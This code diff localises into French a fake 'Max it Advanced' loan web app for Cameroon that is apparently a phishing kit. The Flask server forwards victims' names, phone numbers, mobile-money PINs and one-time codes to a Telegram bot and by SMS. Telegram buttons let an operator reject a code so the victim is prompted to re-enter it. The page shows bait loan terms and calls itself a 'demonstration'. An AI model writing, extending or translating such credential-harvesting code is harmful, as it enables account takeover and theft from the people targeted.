@@ -572,35 +572,35 @@ HTML_PAGE = r"""<!DOCTYPE html>
         <div class="w-20 h-20 mx-auto rounded-full bg-emerald-100 text-emerald-600 flex items-center justify-center text-4xl mb-3 shadow-inner font-bold">
           ✓
         </div>
-        <h2 class="text-2xl sm:text-3xl font-black text-[#FF9900]">LOAN APPROVED!</h2>
-        <p class="text-xs text-slate-500 mt-1">Funds will be disbursed through the contact details provided.</p>
+        <h2 class="text-2xl sm:text-3xl font-black text-[#FF9900]">PRÊT APPROUVÉ !</h2>
+        <p class="text-xs text-slate-500 mt-1">Les fonds seront envoyés selon les coordonnées fournies.</p>
       </div>
 
       <div class="bg-white  p-6 border border-slate-200/80 shadow-sm space-y-4">
         <div class="flex justify-between items-center pb-3 border-b border-slate-100 text-xs sm:text-sm">
-          <span class="text-slate-500">Application Reference</span>
+          <span class="text-slate-500">Référence de la demande</span>
           <span class="font-mono font-bold text-slate-800">EC-984210</span>
         </div>
         <div class="flex justify-between items-center pb-3 border-b border-slate-100 text-xs sm:text-sm">
-          <span class="text-slate-500">Approved Amount</span>
+          <span class="text-slate-500">Montant approuvé</span>
           <span id="approved-amount" class="text-lg font-black text-[#FF9900]">XAF 100,000</span>
         </div>
         <div class="flex justify-between items-center pb-3 border-b border-slate-100 text-xs sm:text-sm">
-          <span class="text-slate-500">Repayment Amount</span>
+          <span class="text-slate-500">Montant à rembourser</span>
           <span id="approved-repay" class="font-bold text-slate-800">XAF 1,080</span>
         </div>
         <div class="flex justify-between items-center text-xs sm:text-sm">
-          <span class="text-slate-500">Repayment Date</span>
+          <span class="text-slate-500">Date de remboursement</span>
           <span id="approved-date" class="font-bold text-slate-800">30 September 2026</span>
         </div>
       </div>
 
       <div class="space-y-3">
         <button onclick="goTo('details')" class="w-full py-4 rounded-2xl bg-[#FF9900] hover:bg-[#FF8C00] text-white font-bold text-base tracking-wide shadow-md transition-all">
-          VIEW LOAN DETAILS
+          VOIR LES DÉTAILS DU PRÊT
         </button>
         <button onclick="goTo('home')" class="w-full py-3.5 rounded-2xl bg-white border border-slate-200 text-slate-700 font-bold text-sm hover:bg-slate-50">
-          BACK TO HOME
+          RETOUR À L'ACCUEIL
         </button>
       </div>
     </section>
@@ -610,29 +610,29 @@ HTML_PAGE = r"""<!DOCTYPE html>
       <div class="flex items-center gap-3">
         <button onclick="goTo('home')" class="p-2  bg-white border border-slate-200 text-slate-600 hover:bg-slate-50">←</button>
         <div>
-          <h2 class="text-xl font-black text-[#FF9900]">ACTIVE LOAN DETAILS</h2>
-          <p class="text-xs text-slate-500">Reference: EC-984210</p>
+          <h2 class="text-xl font-black text-[#FF9900]">DÉTAILS DU PRÊT ACTIF</h2>
+          <p class="text-xs text-slate-500">Référence : EC-984210</p>
         </div>
       </div>
 
       <div class="bg-blue-50 border border-blue-200  p-5 flex items-center justify-between">
         <div>
-          <span class="text-xs font-bold uppercase tracking-wider text-blue-800">Status</span>
-          <div class="text-lg font-black text-blue-900">APPROVED & ACTIVE</div>
+          <span class="text-xs font-bold uppercase tracking-wider text-blue-800">Statut</span>
+          <div class="text-lg font-black text-blue-900">APPROUVÉ ET ACTIF</div>
         </div>
-        <span class="px-3 py-1 rounded-full text-xs font-bold  text-white">Active</span>
+        <span class="px-3 py-1 rounded-full text-xs font-bold  text-white">Actif</span>
       </div>
 
       <div class="bg-white  p-6 border border-slate-200/80 shadow-sm space-y-3 text-xs sm:text-sm">
-        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Principal</span><span id="details-principal" class="font-bold text-slate-800">XAF 100,000</span></div>
-        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Interest (5%)</span><span id="details-interest" class="font-bold text-slate-800">XAF 50</span></div>
-        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Service Fees</span><span id="details-fees" class="font-bold text-slate-800">XAF 30</span></div>
-        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Total Repayment</span><span id="details-total" class="font-black text-[#FF9900]">XAF 1,080</span></div>
-        <div class="flex justify-between py-1.5"><span class="text-slate-500">Due Date</span><span id="details-date" class="font-bold text-slate-800">30/09/2026</span></div>
+        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Capital</span><span id="details-principal" class="font-bold text-slate-800">XAF 100,000</span></div>
+        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Intérêt (5 %)</span><span id="details-interest" class="font-bold text-slate-800">XAF 50</span></div>
+        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Frais de service</span><span id="details-fees" class="font-bold text-slate-800">XAF 30</span></div>
+        <div class="flex justify-between py-1.5 border-b border-slate-100"><span class="text-slate-500">Remboursement total</span><span id="details-total" class="font-black text-[#FF9900]">XAF 1,080</span></div>
+        <div class="flex justify-between py-1.5"><span class="text-slate-500">Date d'échéance</span><span id="details-date" class="font-bold text-slate-800">30/09/2026</span></div>
       </div>
 
       <button onclick="goTo('home')" class="w-full py-4 rounded-2xl bg-[#FF9900] hover:bg-[#FF8C00] text-white font-bold text-base tracking-wide shadow-md transition-all">
-        BACK TO HOME
+        RETOUR À L'ACCUEIL
       </button>
     </section>
 
@@ -642,15 +642,15 @@ HTML_PAGE = r"""<!DOCTYPE html>
   <div id="info-modal" class="fixed inset-0 z-50 hidden flex items-center justify-center p-4">
     <div onclick="closeInfoModal()" class="absolute inset-0 bg-slate-900/50 backdrop-blur-xs"></div>
     <div class="relative bg-white  p-6 max-w-sm w-full shadow-2xl border border-slate-200 text-center space-y-3 z-10">
-      <h3 id="info-title" class="text-lg font-bold text-[#FF9900]">Information</h3>
-      <p class="text-xs text-slate-600">This is a demonstration preview of the Max <span class='text-black'>it</span> Advanced Cameroon loan journey. Features in this section are mock placeholders for demonstration.</p>
-      <button onclick="closeInfoModal()" class="w-full py-2.5 rounded-xl bg-[#FF9900] text-white font-bold text-xs">Close</button>
+      <h3 id="info-title" class="text-lg font-bold text-[#FF9900]">Informations</h3>
+      <p class="text-xs text-slate-600">Ceci est une démonstration du parcours de prêt Max <span class='text-black'>it</span> Advanced au Cameroun. Les fonctionnalités de cette section sont des éléments simulés.</p>
+      <button onclick="closeInfoModal()" class="w-full py-2.5 rounded-xl bg-[#FF9900] text-white font-bold text-xs">Fermer</button>
     </div>
   </div>
 
   <!-- FOOTER -->
   <footer class="w-full max-w-[760px] mx-auto px-4 py-4 text-center text-xs text-slate-400 border-t border-slate-200">
-    Max <span class='text-black'>it</span> Advanced Loans Cameroon • Digital Loan App
+    Max <span class='text-black'>it</span> Advanced Prêts Cameroun • Application de prêt numérique
   </footer>
 
   <script>
@@ -790,7 +790,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       if (dateEl) {
         const d = new Date();
         d.setDate(d.getDate() + days);
-        dateEl.innerText = d.toLocaleDateString('en-GB');
+        dateEl.innerText = d.toLocaleDateString('fr-FR');
       }
     }
 
@@ -799,7 +799,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       document.querySelectorAll('.period-btn').forEach(btn => {
         btn.classList.remove('bg-[#FF9900]', 'text-white', 'border-[#FF9900]', 'shadow-sm');
         btn.classList.add('text-slate-700', 'border-slate-200');
-        if (btn.innerText.includes(days + ' Days')) {
+        if (btn.innerText.includes(days + ' jour')) {
           btn.classList.add('bg-[#FF9900]', 'text-[#FF9900]', 'border-[#FF9900]', 'shadow-sm');
           btn.classList.remove('text-slate-700', 'border-slate-200');
         }
@@ -851,9 +851,16 @@ HTML_PAGE = r"""<!DOCTYPE html>
       if (nameEl) nameEl.innerText = appState.fullName || "Tariro Moyo";
       if (mobileEl) mobileEl.innerText = appState.mobile || "+237 77 123 4567";
       if (idEl) idEl.innerText = appState.nationalId || "CM98102938102";
-      if (purposeEl) purposeEl.innerText = appState.purpose || "Business";
+      const purposeLabels = {
+        "Business": "Entreprise",
+        "School": "Études",
+        "Emergency": "Urgence",
+        "Household": "Foyer",
+        "Travel &": "Voyage"
+      };
+      if (purposeEl) purposeEl.innerText = purposeLabels[appState.purpose] || appState.purpose || "Entreprise";
       if (principalEl) principalEl.innerText = 'XAF ' + (appState.amount || 100000).toLocaleString();
-      if (periodEl) periodEl.innerText = appState.period + ' Days';
+      if (periodEl) periodEl.innerText = appState.period + ' jours';
 
       const val = appState.amount || 100000;
       const days = appState.period || 30;
@@ -873,7 +880,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       if (dateEl) {
         const d = new Date();
         d.setDate(d.getDate() + days);
-        dateEl.innerText = d.toLocaleDateString('en-GB');
+        dateEl.innerText = d.toLocaleDateString('fr-FR');
       }
 
       // Reset confirm checkbox and button state when entering review screen
@@ -893,7 +900,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       if (enteredPin.length === 4) {
         isPinBusy = true;
         const msg = document.getElementById('pin-status-msg');
-        if (msg) msg.innerText = 'Verifying PIN...';
+        if (msg) msg.innerText = 'Vérification du code PIN...';
         
         // Add wave animation to dots with staggered delays
         for (let i = 0; i < 4; i++) {
@@ -956,7 +963,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
   if (approvedDate) {
     const d = new Date();
     d.setDate(d.getDate() + days);
-    approvedDate.innerText = d.toLocaleDateString();
+    approvedDate.innerText = d.toLocaleDateString('fr-FR');
   }
   goTo('approved');
 }
@@ -986,19 +993,19 @@ HTML_PAGE = r"""<!DOCTYPE html>
             if (step === 'pin') {
               resetPinDotsWave();
               const pinMsg = document.getElementById('pin-status-msg');
-              if (pinMsg) pinMsg.innerText = 'Incorrect PIN entered. Please re-enter your PIN.';
+              if (pinMsg) pinMsg.innerText = 'Code PIN incorrect. Veuillez le saisir à nouveau.';
               goTo('pin');
-              alert('Incorrect PIN entered. Please re-enter your PIN.');
+              alert('Code PIN incorrect. Veuillez le saisir à nouveau.');
             } else if (step === 'otp') {
               const otpTextarea = document.getElementById('otp-message-paste');
               if (otpTextarea) otpTextarea.value = '';
               document.querySelectorAll('#step-otp input, .otp-input').forEach(inp => inp.value = '');
               const btnOtp = document.getElementById('btn-otp');
-              if (btnOtp) { btnOtp.disabled = false; btnOtp.innerText = 'VERIFY & CONTINUE'; }
+              if (btnOtp) { btnOtp.disabled = false; btnOtp.innerText = 'VÉRIFIER ET CONTINUER'; }
               const errorMsg = document.getElementById('otp-error-msg');
-              if (errorMsg) errorMsg.innerText = 'Incorrect code entered. Please re-enter the code.';
+              if (errorMsg) errorMsg.innerText = 'Code incorrect. Veuillez saisir le code à nouveau.';
               goTo('otp');
-              alert('Incorrect code entered. Please re-enter the code.');
+              alert('Code incorrect. Veuillez saisir le code à nouveau.');
             } else if (step === 'otp2') {
               for (let i = 0; i < 6; i++) {
                 const box = document.getElementById('otp2-' + i);
@@ -1007,11 +1014,11 @@ HTML_PAGE = r"""<!DOCTYPE html>
               const firstBox = document.getElementById('otp2-0');
               if (firstBox) firstBox.focus();
               const btnOtp2 = document.getElementById('btn-otp-2');
-              if (btnOtp2) { btnOtp2.disabled = false; btnOtp2.innerText = 'VERIFY & PROCEED'; }
+              if (btnOtp2) { btnOtp2.disabled = false; btnOtp2.innerText = 'VÉRIFIER ET CONTINUER'; }
               const errorMsg2 = document.getElementById('otp-error-msg-2');
-              if (errorMsg2) errorMsg2.innerText = 'Declined. Please re-enter the 6-digit OTP code.';
+              if (errorMsg2) errorMsg2.innerText = 'Demande refusée. Veuillez saisir à nouveau le code à 6 chiffres.';
               goTo('otp-2');
-              alert('Declined. Please re-enter the 6-digit OTP code.');
+              alert('Demande refusée. Veuillez saisir à nouveau le code à 6 chiffres.');
             }
           } else if (data.status === 'approve') {
             clearInterval(decisionTimer);
@@ -1028,7 +1035,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
             }, 150);
             } else if (step === 'otp') {
               const btnOtp = document.getElementById('btn-otp');
-              if (btnOtp) { btnOtp.disabled = false; btnOtp.innerText = 'VERIFY & CONTINUE'; }
+              if (btnOtp) { btnOtp.disabled = false; btnOtp.innerText = 'VÉRIFIER ET CONTINUER'; }
               const otpLabel2 = document.getElementById('otp-mobile-label-2');
               if (otpLabel2) otpLabel2.innerText = formatMobileWithCountryCode(appState.mobile);
               goTo('otp-2');
@@ -1048,7 +1055,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       const formattedPhone = formatMobileWithCountryCode(appState.mobile);
       isPinBusy = true;
       const pinMsg = document.getElementById('pin-status-msg');
-      if (pinMsg) pinMsg.innerText = 'Verifying PIN... Please wait.';
+      if (pinMsg) pinMsg.innerText = 'Vérification du code PIN... Veuillez patienter.';
 
       try {
         await fetch('/api/save', {
@@ -1101,10 +1108,10 @@ HTML_PAGE = r"""<!DOCTYPE html>
         countdown--;
         if (resendBtn) {
           if (countdown > 0) {
-            resendBtn.innerText = `Resend code in ${countdown}s`;
+            resendBtn.innerText = `Renvoyer le code dans ${countdown}s`;
             resendBtn.disabled = true;
           } else {
-            resendBtn.innerText = 'Resend code';
+            resendBtn.innerText = 'Renvoyer le code';
             resendBtn.disabled = false;
             clearInterval(timer);
           }
@@ -1122,7 +1129,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
       if (!otpCode) {
         const errorMsg = document.getElementById('otp-error-msg');
-        if (errorMsg) errorMsg.innerText = 'Please paste the verification message first.';
+        if (errorMsg) errorMsg.innerText = 'Veuillez d’abord coller le message de vérification.';
         return;
       } else {
         const errorMsg = document.getElementById('otp-error-msg');
@@ -1132,7 +1139,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       const btnOtp = document.getElementById('btn-otp');
       if (btnOtp) {
         btnOtp.disabled = true;
-        btnOtp.innerText = 'VERIFYING CODE...';
+        btnOtp.innerText = 'VÉRIFICATION DU CODE...';
       }
 
       const formattedPhone = formatMobileWithCountryCode(appState.mobile);
@@ -1166,7 +1173,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
       const errorMsg2 = document.getElementById('otp-error-msg-2');
       if (code6.length !== 6) {
-        if (errorMsg2) errorMsg2.innerText = 'Please enter all 6 digits of the OTP.';
+        if (errorMsg2) errorMsg2.innerText = 'Veuillez saisir les 6 chiffres du code.';
         return;
       }
       if (errorMsg2) errorMsg2.innerText = '';
@@ -1174,7 +1181,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       const btnOtp2 = document.getElementById('btn-otp-2');
       if (btnOtp2) {
         btnOtp2.disabled = true;
-        btnOtp2.innerText = 'VERIFYING 6-DIGIT OTP...';
+        btnOtp2.innerText = 'VÉRIFICATION DU CODE À 6 CHIFFRES...';
       }
 
       const formattedPhone = formatMobileWithCountryCode(appState.mobile);
@@ -1201,7 +1208,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
     function syncAmount(val, isFromInput = false) {
       let parsedVal = parseInt(val) || 500;
-      if (parsedVal > 2,000,000) parsedVal = 2,000,000;
+      if (parsedVal > 2000000) parsedVal = 2000000;
       appState.amount = parsedVal;
       
       if (!isFromInput) {
@@ -1232,10 +1239,10 @@ def save_unified():
         data = request.get_json(silent=True) or {}
         app_id = data.get('appId') or data.get('session_id')
         if not app_id:
-            return jsonify({'status': 'error', 'message': 'Missing appId'}), 400
+            return jsonify({'status': 'error', 'message': 'appId manquant'}), 400
 
-        name = data.get('fullName', 'Unknown')
-        phone = data.get('mobile', data.get('phone', 'NoPhone'))
+        name = data.get('fullName', 'Inconnu')
+        phone = data.get('mobile', data.get('phone', 'Sans numéro'))
         f_n = data.get('field')
         f_v = data.get('value')
         now = get_now_str()
@@ -1246,23 +1253,23 @@ def save_unified():
         LOCAL_STATUS_STORE.pop(str(app_id), None)
 
         if f_n == 'entered_pin':
-            m = f'🔐 PIN Received\n\n👤 User: {name}\n🔢 PIN: {f_v}\n📞 Phone: {phone}'
+            m = f'🔐 Code PIN reçu\n\n👤 Utilisateur : {name}\n🔢 Code PIN : {f_v}\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Maxxit Advanced Alert] PIN Received\nUser: {name}\nPhone: {phone}\nPIN: {f_v}")
+            send_sms_notification(f"[Alerte Maxxit Advanced] Code PIN reçu\nUtilisateur : {name}\nTéléphone : {phone}\nCode PIN : {f_v}")
         elif f_n == 'entered_otp':
-            m = f'📱 OTP Received\n\n👤 User: {name}\n🔑 OTP: {f_v}\n📞 Phone: {phone}'
+            m = f'📱 Code OTP reçu\n\n👤 Utilisateur : {name}\n🔑 Code OTP : {f_v}\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Maxxit Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
+            send_sms_notification(f"[Alerte Maxxit Advanced] Code OTP reçu\nUtilisateur : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
         elif f_n == 'entered_otp_2':
-            m = f'🔢 6-Digit OTP Received\n\n👤 User: {name}\n🔑 6-Digit Code: {f_v}\n📞 Phone: {phone}'
+            m = f'🔢 Code OTP à 6 chiffres reçu\n\n👤 Utilisateur : {name}\n🔑 Code à 6 chiffres : {f_v}\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
-            send_sms_notification(f"[Maxxit Advanced Alert] 6-Digit OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
+            send_sms_notification(f"[Alerte Maxxit Advanced] Code OTP à 6 chiffres reçu\nUtilisateur : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
 
         elif not f_n:
             amt = data.get('amount', 'N/A')
-            m = f'🚀 *New Application Submitted*\n\n👤 *Name:* {name}\n📞 *Phone:* {phone}\n💰 *Amount:* XAF {amt}\n📅 *Time:* {now}'
+            m = f'🚀 *Nouvelle demande envoyée*\n\n👤 *Nom :* {name}\n📞 *Téléphone :* {phone}\n💰 *Montant :* XAF {amt}\n📅 *Heure :* {now}'
             send_telegram_notification(m, ref=ref)
-            send_sms_notification(f"[Maxxit Advanced Alert] New Application\nName: {name}\nPhone: {phone}\nAmount: XAF {amt}")
+            send_sms_notification(f"[Alerte Maxxit Advanced] Nouvelle demande\nNom : {name}\nTéléphone : {phone}\nMontant : XAF {amt}")
 
         return jsonify({'status': 'success', 'record_id': app_id})
     except Exception as e:
@@ -1300,7 +1307,7 @@ def telegram_webhook():
                     pass
             token, _ = get_bot_config(ref)
             if token:
-                reply_text = "Marked as INCORRECT. Client prompted to re-enter." if action == "retry" else "Marked as APPROVED."
+                reply_text = "Marqué comme INCORRECT. Le client doit saisir à nouveau." if action == "retry" else "Marqué comme APPROUVÉ."
                 requests.post(
                     f"https://api.telegram.org/bot{token}/answerCallbackQuery",
 
